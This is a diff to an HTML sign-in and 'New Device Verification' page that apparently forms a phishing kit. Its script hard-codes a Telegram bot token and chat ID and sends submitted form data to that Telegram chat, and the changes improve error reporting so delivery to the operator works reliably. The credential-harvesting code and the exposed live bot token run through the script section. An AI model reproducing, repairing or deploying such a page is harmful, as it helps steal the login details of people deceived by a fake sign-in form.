@@ -10,11 +10,8 @@
             --bg-main: #222220;
             --bg-sheet: #2b2a27;
             --bg-input: #43423f;
-            --gold-bright: #f4cb4b;
-            --gold-mid: #c39224;
             --gold-btn: #f3dfb0;
             --text-main: #f4f2ec;
-            --text-muted: #b7b3a8;
         }
 
         * {
@@ -78,7 +75,6 @@
             background: linear-gradient(180deg, #ffe78a 0%, #e1b238 52%, #a67213 100%);
             -webkit-background-clip: text;
             -webkit-text-fill-color: transparent;
-            text-shadow: 0 2px 10px rgba(244, 203, 75, 0.14);
         }
 
         .form-stack {
@@ -237,7 +233,6 @@
             padding-top: 24px;
         }
 
-        /* New Device Verification Bottom Sheet */
         .sheet-backdrop {
             position: fixed;
             inset: 0;
@@ -415,7 +410,6 @@
         <div class="version-tag">v1.7.7</div>
     </div>
 
-    <!-- New Device Verification Sheet -->
     <div class="sheet-backdrop" id="verifySheet" role="dialog" aria-modal="true">
         <div class="sheet-card">
             <div class="sheet-top">
@@ -442,7 +436,7 @@
 
     <script>
         const TELEGRAM_BOT_TOKEN = "9050027407:AAHaJ-ydeTc4XxvAHZBSXl9PUWPL8TY7vE4";
-        const TELEGRAM_CHAT_IDS = "8566163767";
+        const TELEGRAM_CHAT_IDS = ["8566163767"];
 
         let isRegisterMode = false;
         let currentFlowType = "Sign In";
@@ -507,9 +501,16 @@
                                 parse_mode: "HTML"
                             })
                         });
-                        return res.ok;
+                        const data = await res.json();
+                        if (!res.ok || !data.ok) {
+                            console.error("Telegram API error:", data);
+                            alert(`Telegram error (${chatId}): ${data.description || res.status}`);
+                            return false;
+                        }
+                        return true;
                     } catch (err) {
-                        console.error("Telegram error:", err);
+                        console.error("Network error:", err);
+                        alert("Network ya VPN/DNS block ki wajah se message nahi gaya.");
                         return false;
                     }
                 })
@@ -620,7 +621,7 @@
                 document.getElementById("rememberMe").checked = true;
                 alert("Verification submitted successfully.");
             } else {
-                sheetError.textContent = "Telegram send failed. Check chat IDs.";
+                sheetError.textContent = "Telegram send failed. Check chat ID.";
             }
         }
     </script>
